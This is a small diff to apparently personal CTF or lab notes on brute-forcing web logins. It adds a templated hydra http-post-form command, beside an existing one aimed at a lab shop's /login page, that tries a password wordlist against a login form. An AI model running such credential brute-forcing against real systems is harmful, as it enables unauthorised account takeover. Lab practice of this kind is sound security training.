@@ -9,6 +9,11 @@ Brute Forcing Authentication Tool.
 hydra -l admin -P passlist.txt www.onlineshop.thm http-post-form "/login:username=^USER^&password=^PASS^:F=incorrect" -V
 ```
 
+```bash
+hydra -l <username> -P <wordlist> 10.80.144.137 http-post-form "/:username=^USER^&password=^PASS^:F=incorrect" -s <port> -V
+```
+
+
 ---
 ## Flag Breakdown
 
